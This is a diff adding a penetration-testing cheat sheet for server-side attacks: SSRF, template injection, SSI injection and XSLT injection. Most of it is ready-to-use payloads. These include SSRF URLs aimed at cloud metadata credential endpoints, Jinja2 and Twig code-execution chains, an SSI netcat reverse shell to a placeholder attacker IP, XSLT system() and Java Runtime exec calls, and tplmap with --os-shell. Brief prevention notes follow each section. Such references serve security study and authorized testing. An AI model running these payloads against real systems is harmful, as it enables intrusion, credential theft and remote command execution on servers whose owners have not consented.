@@ -1,0 +1,199 @@
+==================================================================
+SERVER-SIDE ATTACKS -- CHEAT SHEET
+SSRF  |  SSTI  |  SSI Injection  |  XSLT Injection
+==================================================================
+
+
+##################################################################
+# 1. SSRF (Server-Side Request Forgery)
+##################################################################
+
+# --- Where to look ---
+# "Import from URL", webhooks, PDF generators, image fetchers, URL preview,
+# anything that fetches a resource server-side based on user input
+
+# --- Internal port scanning ---
+http://127.0.0.1:22        # SSH
+http://127.0.0.1:3306      # MySQL
+http://127.0.0.1:6379      # Redis
+http://127.0.0.1:8080      # Internal admin panel
+
+# --- Cloud metadata endpoints (high value) ---
+http://169.254.169.254/latest/meta-data/iam/security-credentials/     # AWS
+http://169.254.169.254/latest/meta-data/                              # AWS (list)
+http://metadata.google.internal/computeMetadata/v1/                   # GCP (needs header Metadata-Flavor: Google)
+http://169.254.169.254/metadata/instance?api-version=2021-02-01       # Azure (needs header Metadata: true)
+
+# --- Local file read ---
+file:///etc/passwd
+file:///var/www/html/config.php
+
+# --- Gopher (smuggle raw protocol data to internal services) ---
+gopher://127.0.0.1:6379/_SET%20key%20value      # Redis command injection
+gopher://127.0.0.1:11211/_stats                 # Memcached
+
+# --- Blind SSRF confirmation ---
+python3 -m http.server 8000                     # Host a listener
+# Point the vulnerable feature at: http://OUR_IP:8000/ssrf-test
+# A hit in your server log confirms blind SSRF (even with no visible response)
+
+sudo tcpdump -i tun0 icmp                       # Alternative: confirm via ping if target can reach you
+
+# --- Prevention ---
+# Whitelist allowed destination hosts
+# Block internal ranges: 127.0.0.0/8, 10.0.0.0/8, 169.254.0.0/16, 192.168.0.0/16
+# Disable unneeded URL schemes (only http/https, block file://, gopher://, dict://)
+
+
+##################################################################
+# 2. SSTI (Server-Side Template Injection)
+##################################################################
+
+# --- Polyglot probe (works across most engines) ---
+${{<%[%'"}}%\.
+# A malformed response or server error confirms SSTI, even before
+# you know which template engine is in use
+
+# --- Fingerprinting by syntax ---
+{{7*7}}        -> 49    # Jinja2 (Python) or Twig (PHP)
+${7*7}         -> 49    # FreeMarker (Java) or Velocity
+#{7*7}         -> 49    # Ruby ERB (also <%= 7*7 %>)
+*{7*7}         -> error # Thymeleaf (Java) -- needs th: attribute context
+
+# --- Disambiguate Jinja2 vs Twig ---
+{{7*'7'}}
+# Jinja2 -> '7777777'  (Python string repetition)
+# Twig   -> error       (PHP doesn't support this operation)
+
+# --- Jinja2 (Python) exploitation ---
+{{config}}
+# Dump Flask app config -- sometimes reveals SECRET_KEY directly
+
+{{request.application.__globals__.__builtins__.__import__('os').popen('id').read()}}
+# Full RCE chain: request object -> globals -> builtins -> import os -> popen
+
+{{''.__class__.__mro__[1].__subclasses__()}}
+# List all Python subclasses -- find index of one with file/process access
+# (e.g. subprocess.Popen) then call it directly
+
+{{cycler.__init__.__globals__.os.popen('id').read()}}
+# Alternative gadget chain if the request object isn't available
+
+# --- Twig (PHP) exploitation ---
+{{_self.env.registerUndefinedFilterCallback('exec')}}{{_self.env.getFilter('id')}}
+# Registers 'exec' as an undefined-filter callback, then triggers it
+
+{{['id']|filter('system')}}
+# Alternative Twig RCE syntax (version dependent)
+
+# --- Automated -- tplmap ---
+git clone https://github.com/epinna/tplmap
+python3 tplmap.py -u 'http://target/page?name=*'
+# * marks the injection point -- tplmap detects engine automatically
+
+python3 tplmap.py -u 'http://target/page?name=*' --os-shell
+# Drops into an interactive OS shell once SSTI is confirmed
+
+# --- Prevention ---
+# Never pass raw user input directly to render() / template string
+# Always pass it as a template VARIABLE instead
+# Use sandboxed environments (Jinja2 SandboxedEnvironment)
+# Use logic-less template engines (Mustache) where code execution isn't possible
+
+
+##################################################################
+# 3. SSI INJECTION (Server Side Includes)
+##################################################################
+
+# Older Apache/IIS feature -- .shtml/.shtm pages process embedded directives.
+# Requires: file served with correct extension AND Options +Includes enabled
+
+<!--#printenv -->
+# Print all environment variables
+
+<!--#exec cmd="id" -->
+# Execute an OS command directly
+
+<!--#include file="/etc/passwd" -->
+# Include a local file's content into the rendered page
+
+<!--#include virtual="/cgi-bin/some_script" -->
+# Include output of a server-side script
+
+<!--#exec cmd="nc OUR_IP OUR_PORT -e /bin/sh" -->
+# Reverse shell via the exec directive
+
+# If injection doesn't fire:
+# - Check the response Content-Type (should be text/html via SSI processing)
+# - Check the file extension is .shtml/.shtm (SSI usually only processes these)
+
+# --- Prevention ---
+# Disable SSI entirely if unused: Options -Includes
+# Strictly sanitize any user input that could reach an .shtml file
+
+
+##################################################################
+# 4. XSLT INJECTION
+##################################################################
+
+# XSLT transforms XML -> other formats. Unsanitized user input embedded
+# in a stylesheet lets you inject XSLT elements.
+
+# --- Read a local file ---
+<xsl:value-of select="document('/etc/passwd')"/>
+
+# --- Fingerprint the processor ---
+<xsl:value-of select="system-property('xsl:vendor')"/>
+<xsl:value-of select="system-property('xsl:version')"/>
+# libxslt (PHP/Python), Saxon (Java), Xalan (Java) each support different extensions
+
+# --- RCE via PHP XSLT processor (libxslt + PHP extension functions) ---
+<?xml version="1.0" encoding="UTF-8"?>
+<xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform">
+  <xsl:template match="/">
+    <xsl:value-of select="php:function('system', 'id')" xmlns:php="http://php.net/xsl"/>
+  </xsl:template>
+</xsl:stylesheet>
+
+# --- Java processor (Saxon) RCE via reflection (if extensions enabled) ---
+<xsl:stylesheet version="2.0"
+  xmlns:xsl="http://www.w3.org/1999/XSL/Transform"
+  xmlns:rt="http://xml.apache.org/xalan/java/java.lang.Runtime"
+  xmlns:ob="http://xml.apache.org/xalan/java/java.lang.Object">
+  <xsl:variable name="rtobject" select="rt:getRuntime()"/>
+  <xsl:variable name="command" select="rt:exec($rtobject,'id')"/>
+</xsl:stylesheet>
+
+# --- Prevention ---
+# Never embed unsanitized user input directly into an XSLT stylesheet
+# Disable processor extension functions (php:function, Java reflection) unless required
+
+
+##################################################################
+# DECISION GUIDE
+##################################################################
+
+App has a URL-fetching feature (webhook, import, preview)
+  -> Test SSRF: point at 127.0.0.1, then cloud metadata, then file://
+
+Request fires but you see no response
+  -> Blind SSRF: use an OOB listener (http.server or tcpdump)
+
+User input appears directly reflected with {{ }} or similar syntax
+  -> Test SSTI polyglot, then fingerprint with {{7*7}}
+
+Confirmed Jinja2
+  -> __globals__.__builtins__.__import__('os') chain for RCE
+
+Confirmed Twig
+  -> _self.env.registerUndefinedFilterCallback for RCE
+
+Page extension is .shtml/.shtm and input seems unescaped
+  -> Test SSI directives: <!--#exec cmd='id' -->
+
+App processes XML with an XSLT stylesheet, input reaches it
+  -> Test document() for file read, php:function() for RCE (if libxslt/PHP)
+
+==================================================================
+END OF CHEAT SHEET
+==================================================================
